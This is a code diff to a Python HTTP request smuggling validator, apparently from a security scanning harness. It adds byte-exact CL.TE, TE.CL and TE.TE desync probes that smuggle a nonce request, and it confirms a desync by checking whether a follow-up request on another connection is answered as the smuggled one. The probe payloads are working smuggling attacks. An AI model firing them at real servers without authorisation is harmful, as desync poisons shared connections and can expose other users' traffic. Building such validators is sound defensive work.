@@ -179,6 +179,10 @@ class HttpRequestSmugglingValidator(Validator):
                     raw_output="",
                 )
             
+            from harness import wire_raw
+            if wire_raw.real_network(self.run_context):
+                return await self._validate_on_the_wire(finding, exchange)
+
             # Perform HRS tests
             failures = SendFailures()
             tests = await self._perform_hrs_tests(base_url, exchange, failures)
@@ -198,13 +202,11 @@ class HttpRequestSmugglingValidator(Validator):
             else:
                 severity = "low"
             
-            # RETIRED (review 2026-09-09): a status change / unexpected length / 404
-            # from these probes is NOT a confirmed desync -- _send_raw_request uses
-            # ordinary httpx and cannot guarantee the claimed raw CL/TE framing or the
-            # front-end/back-end connection relationship. This no longer emits a
-            # confirmed verdict; a match is a CANDIDATE. Re-qualify: protocol-specific
-            # raw transport that controls framing on a kept-alive connection, proven
-            # against a paired front-end/back-end desync fixture; only then confirmed=True.
+            # The sampler path (the run's client is substituted): a status change /
+            # unexpected length / 404 from these probes is NOT a confirmed desync --
+            # _send_raw_request uses ordinary httpx and cannot guarantee the claimed
+            # CL/TE framing. A match is a CANDIDATE; only the wire path
+            # (_validate_on_the_wire) can confirm.
             summary_parts = []
             if vulnerable:
                 summary_parts.append(
@@ -240,6 +242,144 @@ class HttpRequestSmugglingValidator(Validator):
                 raw_output=traceback.format_exc(),
             )
     
+    # -- the wire path: byte-exact framing (harness/wire_raw.py) -------------
+
+    async def _wire(self, method: str, url: str, headers=(), body: bytes = b"",
+                    failures=None, timeout: float | None = None):
+        """One byte-exact request on its own connection; the WireResult."""
+        from harness import wire_raw
+        if failures is not None:
+            failures.attempted += 1
+        result = await wire_raw.send_raw_h1(
+            self.run_context, method, url,
+            headers=[("User-Agent", self.user_agent), *headers], body=body,
+            capability=self.get_name(), timeout=timeout or min(self.timeout, 10.0))
+        outcome = result.outcomes[0] if result.outcomes else None
+        if failures is not None and outcome is not None and not outcome.ok:
+            failures.outcome(SendFailures.label(method, url), outcome)
+        return result
+
+    def _probes(self, url: str, nonce: str) -> list[tuple[str, list, bytes]]:
+        """(name, headers, body) of each desync probe. Each smuggles the prefix
+        of a request for /<nonce>; on a desynced pair the next request through
+        the front end becomes that request's tail, so its answer is the
+        answer for /<nonce>."""
+        from urllib.parse import urlsplit
+        host = urlsplit(url).netloc
+        prefix = f"GET /{nonce} HTTP/1.1\r\nX-Ignore: X".encode()
+        cl_te = b"0\r\n\r\n" + prefix
+        smuggled = (f"GET /{nonce} HTTP/1.1\r\nHost: {host}\r\n"
+                    f"Content-Type: application/x-www-form-urlencoded\r\n"
+                    f"Content-Length: 10\r\n\r\nx=").encode()
+        size_line = f"{len(smuggled):x}\r\n".encode()
+        te_cl = size_line + smuggled + b"\r\n0\r\n\r\n"
+        form = ("Content-Type", "application/x-www-form-urlencoded")
+        return [
+            ("cl_te", [form, ("Content-Length", str(len(cl_te))),
+                       ("Transfer-Encoding", "chunked")], cl_te),
+            ("te_cl", [form, ("Content-Length", str(len(size_line))),
+                       ("Transfer-Encoding", "chunked")], te_cl),
+            ("te_te", [form, ("Content-Length", str(len(cl_te))),
+                       ("Transfer-Encoding", "chunked"), ("Transfer-encoding", "identity")], cl_te),
+            ("te_te", [form, ("Content-Length", str(len(cl_te))),
+                       ("Transfer-Encoding", " chunked")], cl_te),
+        ]
+
+    async def _validate_on_the_wire(self, finding: Finding, exchange: HttpExchange) -> ValidationResult:
+        """Desync probes with the exact framing on the wire.
+
+        A baseline GET of the page, then for each probe: the probe on its own
+        connection, a follow-up GET on a NEW connection, and -- when the
+        follow-up came back as the smuggled request (its status left the
+        baseline's and it answered for /<nonce>: the nonce in its body, or a
+        404 where the page answers otherwise) -- a re-baseline GET that must
+        answer like the baseline again. That is a confirmed desync: the
+        front end and the back end framed the probe differently, and the
+        back end joined the probe's leftover bytes to a different client's
+        request. A single server that frames the probe either way cannot do
+        that (the follow-up shares no connection with the probe). Anything
+        weaker -- an unexpected probe answer, a follow-up change that does
+        not settle back -- stays a candidate. Stops at the first confirmed
+        probe: the pair's shared connection is poisoned after it."""
+        import secrets
+        url = exchange.url
+        failures = SendFailures()
+        base = await self._wire("GET", url, failures=failures)
+        if base.response is None:
+            if failures.failures:
+                return failures.result(self.name, finding.vulnerability_class,
+                                       "HTTP smuggling baseline")
+            return ValidationResult(self.name, "error", finding.vulnerability_class,
+                                    summary=f"HTTP smuggling baseline got no answer: {base.error}")
+        baseline = base.response.status
+        tests: list[SmugglingTestResult] = []
+        seen: set[str] = set()
+        for name, headers, body in self._probes(url, "hrs" + secrets.token_hex(6)):
+            nonce = body.split(b"GET /", 1)[1].split(b" ", 1)[0].decode()
+            probe = await self._wire("POST", url, headers, body, failures=failures)
+            if not probe.executed:
+                tests.append(SmugglingTestResult(name, False, "low",
+                                                 f"{name.upper()} probe not sent: {probe.error}", "", 0.0))
+                continue
+            follow = await self._wire("GET", url, failures=failures)
+            f = follow.response
+            hit = (f is not None and f.status != baseline
+                   and (nonce in f.text or (f.status == 404 and baseline != 404)))
+            if hit:
+                again = await self._wire("GET", url, failures=failures)
+                settled = again.response is not None and again.response.status == baseline
+                evidence = (f"baseline GET {baseline}; {name.upper()} probe sent byte-exact "
+                            f"({len(probe.sent)} bytes, CL and TE as written); follow-up GET on a "
+                            f"new connection answered {f.status} for the smuggled /{nonce}"
+                            f"{' (nonce in body)' if nonce in f.text else ''}; re-baseline "
+                            f"{again.response.status if again.response else 'unanswered'}")
+                if settled:
+                    tests.append(SmugglingTestResult(
+                        name, True, "critical",
+                        f"{name.upper()} desync confirmed: a different connection's request was "
+                        f"answered as the smuggled one", evidence, 0.95))
+                    break
+                tests.append(SmugglingTestResult(
+                    name, True, "high", f"{name.upper()} follow-up changed but did not settle back",
+                    evidence, 0.6))
+            elif probe.response is None or probe.response.status >= 500:
+                # A probe the back end hangs on (it waits for bytes the front end
+                # never forwarded) or fails on: the timing/error signal of a desync.
+                what = (f"answered {probe.response.status}" if probe.response is not None
+                        else f"got no answer ({probe.error})")
+                tests.append(SmugglingTestResult(
+                    name, True, "medium", f"{name.upper()} probe {what}",
+                    f"baseline {baseline}; probe {what}", 0.5))
+            elif name not in seen:
+                tests.append(SmugglingTestResult(name, False, "low",
+                                                 f"No {name.upper()} desync detected", "", 0.1))
+            seen.add(name)
+
+        confirmed = [t for t in tests if t.vulnerable and t.confidence >= 0.95]
+        leads = [t for t in tests if t.vulnerable and t not in confirmed]
+        raw = self._build_raw_output(tests)
+        if confirmed:
+            t = confirmed[0]
+            return ValidationResult(
+                self.name, "confirmed", finding.vulnerability_class, confidence=0.95,
+                summary=f"HTTP Request Smuggling confirmed ({t.test_type.upper()}): {t.detail}",
+                evidence=t.evidence, raw_output=raw)
+        if failures.failures and not leads:
+            return failures.result(self.name, finding.vulnerability_class,
+                                   "HTTP smuggling CL_TE/TE_CL/TE_TE")
+        if leads:
+            return ValidationResult(
+                self.name, "not_confirmed", finding.vulnerability_class, confidence=0.4,
+                summary="HTTP Request Smuggling CANDIDATE (not confirmed): "
+                        + " | ".join(f"{t.test_type.upper()}: {t.detail}" for t in leads),
+                limitation="The framing went out byte-exact, but no follow-up on another "
+                           "connection was answered as the smuggled request and settled back.",
+                evidence=self._build_evidence(tests), raw_output=raw)
+        return ValidationResult(
+            self.name, "not_confirmed", finding.vulnerability_class, confidence=0.1,
+            summary="No HTTP Request Smuggling anomalies detected (framing sent byte-exact)",
+            evidence=self._build_evidence(tests), raw_output=raw)
+
     def _get_base_url(self, url: str) -> str:
         """Extract base URL from a full URL."""
         from urllib.parse import urlparse
